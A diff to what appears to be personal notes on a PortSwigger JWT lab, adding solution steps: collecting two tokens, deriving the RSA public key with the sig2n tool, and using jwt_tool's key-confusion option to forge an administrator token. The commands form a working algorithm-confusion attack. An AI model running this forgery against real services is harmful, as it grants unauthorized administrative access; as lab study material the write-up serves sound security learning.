@@ -235,9 +235,19 @@ You can log in to your own account using the following credentials: `wiener:pete
 
 - Solution
 
-    1.
-    2.
-    3. https://github.com/nu11secur1ty/rsa_sign2n/blob/main/jwt_forgery.py
+    1. Log in as `wiener:peter`, copy JWT and log out. Repeat.
+    2. Run
+        ```sh
+        docker run --rm -it portswigger/sig2n <token1> <token2>
+        ```
+    3. Try out keys, when correct one is found, run:
+        ```sh
+        echo -n 'token' | base64 -d > public.pem
+        ```
+    4. Finally try an *RSA Key Confusion Exploit*
+        ```sh
+        jwt_tool.py -r request.txt -I -pc sub -pv administrator -X k -pk public.pem -v
+        ```
 
 </details>
 
